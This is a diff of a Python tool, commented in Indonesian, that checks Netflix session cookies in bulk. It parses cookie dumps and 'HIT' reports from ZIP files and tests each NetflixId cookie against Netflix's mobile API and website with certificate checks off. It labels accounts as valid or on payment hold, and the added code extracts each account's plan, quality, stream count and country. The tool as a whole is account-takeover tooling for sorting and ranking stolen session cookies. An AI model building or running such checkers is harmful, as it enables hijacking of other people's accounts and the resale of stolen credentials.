@@ -77,9 +77,94 @@ WEB_HEADERS = {
 }
 
 
+def extract_plan_from_html(html: str) -> dict:
+    """
+    Mengekstrak info paket/plan, kualitas, dan jumlah stream dari HTML Netflix.
+    """
+    info = {
+        "plan": "Tidak diketahui",
+        "quality": "",
+        "streams": None,
+        "country": "",
+    }
+    if not html:
+        return info
+
+    # Normalisasi escaped quote agar regex mudah membaca JSON
+    normalized = html.replace('\\"', '"')
+
+    # 1. Cari nama paket (berbagai kemungkinan key di Netflix)
+    plan_patterns = [
+        r'"localizedPlanName"\s*:\s*"([^"]+)"',
+        r'"planName"\s*:\s*"([^"]+)"',
+        r'"memberPlan"\s*:\s*"([^"]+)"',
+        r'"currentPlan"\s*:\s*"([^"]+)"',
+        r'"plan"\s*:\s*\{[^}]*?"name"\s*:\s*"([^"]+)"',
+        r'"subscriptionPlan"\s*:\s*"([^"]+)"',
+        r'"planCode"\s*:\s*"([^"]+)"',
+    ]
+    for pat in plan_patterns:
+        m = re.search(pat, normalized, re.IGNORECASE)
+        if m and m.group(1):
+            info["plan"] = m.group(1).strip()
+            break
+
+    # 2. Cari kualitas video (UHD / HD / SD)
+    q_match = re.search(r'"videoQuality"\s*:\s*"([^"]+)"', normalized, re.IGNORECASE)
+    if q_match:
+        info["quality"] = q_match.group(1).strip().upper()
+    else:
+        # Fallback deteksi teks umum
+        upper_html = normalized.upper()
+        if "ULTRA HD" in upper_html or "4K" in upper_html:
+            info["quality"] = "UHD"
+        elif "HD" in upper_html and "SD" not in upper_html:
+            info["quality"] = "HD"
+        elif "SD" in upper_html:
+            info["quality"] = "SD"
+
+    # 3. Cari jumlah stream bersamaan (maxStreams / simultaneousStreams)
+    s_match = re.search(r'"(?:maxStreams|simultaneousStreams|streams)"\s*:\s*(\d+)', normalized, re.IGNORECASE)
+    if s_match:
+        try:
+            info["streams"] = int(s_match.group(1))
+        except ValueError:
+            pass
+
+    # 4. Cari negara
+    c_match = re.search(r'"countryOfSignup"\s*:\s*"([A-Z]{2})"', normalized)
+    if c_match:
+        info["country"] = c_match.group(1)
+
+    # 5. Jika nama plan masih Tidak diketahui, inferensi dari Streams/Quality
+    if info["plan"] == "Tidak diketahui":
+        streams = info["streams"]
+        quality = info["quality"]
+        if streams == 4 or quality == "UHD":
+            info["plan"] = "Premium (4K)"
+        elif streams == 2 or quality == "HD":
+            info["plan"] = "Standard (HD)"
+        elif streams == 1 or quality == "SD":
+            info["plan"] = "Basic (SD)"
+        elif "ADS" in normalized.upper() or "WITH ADS" in normalized.upper():
+            info["plan"] = "Standard with Ads"
+
+    # Tambahkan detail kualitas & streams ke label jika ada
+    if info["plan"] != "Tidak diketahui":
+        extra = []
+        if info["quality"]:
+            extra.append(info["quality"])
+        if info["streams"]:
+            extra.append(f"{info['streams']} Streams")
+        if extra and "(" not in info["plan"]:
+            info["plan"] = f"{info['plan']} ({' • '.join(extra)})"
+
+    return info
+
+
 def parse_hit_report(content: str) -> list[tuple[str, str]]:
     """
-    Mendeteksi dan mem-parsing file laporan multi-HIT (seperti hasil tools Telegram)
+    Mendeteksi dan mem-parsing file laporan multi-HIT
     yang berisi baris '• Cookie: NetflixId=...' dan '• Email: ...'.
     """
     hits = []
@@ -114,7 +199,6 @@ def parse_hit_report(content: str) -> list[tuple[str, str]]:
     if hits:
         return hits
 
-    # Fallback jika ada beberapa NetflixId tersebar dalam teks
     matches = re.findall(r"(NetflixId=[^\s]+(?:;\s*SecureNetflixId=[^\s]+)?)", content)
     if matches:
         return [(f"HIT #{i + 1}", m) for i, m in enumerate(matches)]
@@ -132,7 +216,6 @@ def parse_cookie_content(content: str) -> dict:
             return text
         return text.encode("ascii", "ignore").decode("ascii")
 
-    # 1. JSON (array objek)
     try:
         data = json.loads(content)
         if isinstance(data, list):
@@ -146,7 +229,6 @@ def parse_cookie_content(content: str) -> dict:
     except json.JSONDecodeError:
         pass
 
-    # 2. Netscape (tab-separated)
     for line in content.splitlines():
         line = line.strip()
         if not line or (line.startswith("#") and not line.startswith("#HttpOnly_")):
@@ -157,7 +239,6 @@ def parse_cookie_content(content: str) -> dict:
     if cookies:
         return cookies
 
-    # 3. String mentah "key=value; key2=value2"
     for pair in content.split(";"):
         if "=" in pair:
             key, value = pair.split("=", 1)
@@ -166,7 +247,6 @@ def parse_cookie_content(content: str) -> dict:
             if key_clean and val_clean:
                 cookies[key_clean] = val_clean
 
-    # 4. Regex fallback khusus NetflixId / SecureNetflixId jika ada teks campuran
     if "NetflixId" not in cookies:
         nid_match = re.search(r"NetflixId=([^\s;]+)", content)
         if nid_match:
@@ -179,13 +259,18 @@ def parse_cookie_content(content: str) -> dict:
     return cookies
 
 
-def check_cookie_validity(cookies: dict) -> tuple[bool, str]:
-    """Verifikasi Ganda: API Mobile & Web (deteksi Hold Pay). Hanya wajib NetflixId."""
+def check_cookie_validity(cookies: dict) -> tuple[bool, str, dict]:
+    """
+    Verifikasi Ganda: API Mobile & Web (deteksi Hold Pay + ekstrak paket/plan).
+    Mengembalikan (is_valid, reason, details_dict).
+    """
+    details = {"plan": "Tidak diketahui", "country": "-"}
+
     netflix_id = cookies.get("NetflixId")
     secure_netflix_id = cookies.get("SecureNetflixId")
 
     if not netflix_id:
-        return False, "Cookie NetflixId tidak ditemukan"
+        return False, "Cookie NetflixId tidak ditemukan", details
 
     def safe_str(s):
         if not isinstance(s, str):
@@ -211,7 +296,7 @@ def check_cookie_validity(cookies: dict) -> tuple[bool, str]:
             verify=False,
         )
         if response.status_code != 200:
-            return False, "Gagal API (HTTP Error)"
+            return False, "Gagal API (HTTP Error)", details
         data = response.json()
         token = (
             (data.get("value") or {})
@@ -221,13 +306,13 @@ def check_cookie_validity(cookies: dict) -> tuple[bool, str]:
             .get("token")
         )
         if not token:
-            return False, "Gagal generate token (Cookie mati)"
+            return False, "Gagal generate token (Cookie mati)", details
     except (RequestException, json.JSONDecodeError, KeyError):
-        return False, "Gagal API (Request Error)"
+        return False, "Gagal API (Request Error)", details
     finally:
         session_mobile.close()
 
-    # LANGKAH 2: Verifikasi Web & Deteksi Hold Pay
+    # LANGKAH 2: Verifikasi Web & Deteksi Hold Pay + Ekstrak Plan
     session_web = requests.Session()
     for k, v in cookies.items():
         safe_v = safe_str(urllib.parse.unquote(v))
@@ -237,9 +322,15 @@ def check_cookie_validity(cookies: dict) -> tuple[bool, str]:
 
     try:
         web_resp = session_web.get(WEB_CHECK_URL, timeout=10, allow_redirects=True)
+        html_text = web_resp.text or ""
+        html_lower = html_text.lower()
 
-        # Cek teks Hold Pay terlebih dahulu
-        html_lower = web_resp.text.lower()
+        # Ekstrak info paket dari HTML sebelum mengecek Hold Pay
+        parsed_plan = extract_plan_from_html(html_text)
+        details["plan"] = parsed_plan.get("plan", "Tidak diketahui")
+        details["country"] = parsed_plan.get("country") or "-"
+
+        # Cek Hold Pay
         hold_keywords = [
             "update your payment information",
             "unable to process your last payment",
@@ -250,49 +341,60 @@ def check_cookie_validity(cookies: dict) -> tuple[bool, str]:
         ]
         for keyword in hold_keywords:
             if keyword in html_lower:
-                return False, "Hold Pay (Tagihan belum dibayar)"
+                return False, "Hold Pay (Tagihan belum dibayar)", details
 
         if "login" in web_resp.url.lower():
-            # Jika hanya ada NetflixId (tanpa SecureNetflixId), redirect login di web wajar.
-            # Selama API Mobile berhasil generate token, anggap valid.
             if not secure_netflix_id:
-                return True, "Valid (Mobile API)"
-            return False, "Cookie mati (Redirect ke Login)"
+                return True, "Valid (Mobile API)", details
+            return False, "Cookie mati (Redirect ke Login)", details
 
         if "billing" in web_resp.url.lower() or "youraccount" in web_resp.url.lower():
-            return False, "Hold Pay / Suspend"
+            return False, "Hold Pay / Suspend", details
 
         if web_resp.status_code == 200:
-            return True, "Valid"
+            return True, "Valid", details
 
     except RequestException:
-        return False, "Gagal cek Web"
+        return False, "Gagal cek Web", details
     finally:
         session_web.close()
 
-    return False, "Tidak diketahui"
+    return False, "Tidak diketahui", details
 
 
 def process_cookie_content(content: str, filename: str) -> dict:
-    """Memproses satu konten cookie dan mengembalikan status validasi."""
+    """Memproses satu konten cookie dan mengembalikan status validasi + plan."""
     try:
         cookies = parse_cookie_content(content)
         if not cookies:
-            return {"filename": filename, "valid": False, "error": "Tidak ada cookie valid."}
+            return {"filename": filename, "valid": False, "plan": "Tidak diketahui", "error": "Tidak ada cookie valid."}
 
         if "NetflixId" not in cookies:
-            return {"filename": filename, "valid": False, "error": "Cookie NetflixId tidak ditemukan."}
+            return {"filename": filename, "valid": False, "plan": "Tidak diketahui", "error": "Cookie NetflixId tidak ditemukan."}
 
-        is_valid, reason = check_cookie_validity(cookies)
+        is_valid, reason, details = check_cookie_validity(cookies)
 
         if is_valid:
             cookie_string = ";".join(f"{k}={v}" for k, v in cookies.items())
-            return {"filename": filename, "valid": True, "cookie_string": cookie_string, "status": reason}
+            return {
+                "filename": filename,
+                "valid": True,
+                "cookie_string": cookie_string,
+                "status": reason,
+                "plan": details.get("plan", "Tidak diketahui"),
+                "country": details.get("country", "-"),
+            }
         else:
-            return {"filename": filename, "valid": False, "error": reason}
+            return {
+                "filename": filename,
+                "valid": False,
+                "plan": details.get("plan", "Tidak diketahui"),
+                "country": details.get("country", "-"),
+                "error": reason,
+            }
 
     except Exception as e:
-        return {"filename": filename, "valid": False, "error": f"Error: {str(e)}"}
+        return {"filename": filename, "valid": False, "plan": "Tidak diketahui", "error": f"Error: {str(e)}"}
 
 
 def extract_cookie_files_from_zip(zip_bytes: bytes) -> list[tuple[str, str]]:
@@ -332,7 +434,6 @@ def extract_cookie_files_from_zip(zip_bytes: bytes) -> list[tuple[str, str]]:
                 raw = zf.read(info.filename)
                 text = raw.decode("utf-8", errors="ignore")
 
-                # Cek apakah file .txt adalah laporan multi-HIT
                 if info.filename.lower().endswith(".txt") and ("• Cookie:" in text or "Cookie:" in text):
                     hits = parse_hit_report(text)
                     if len(hits) > 1:
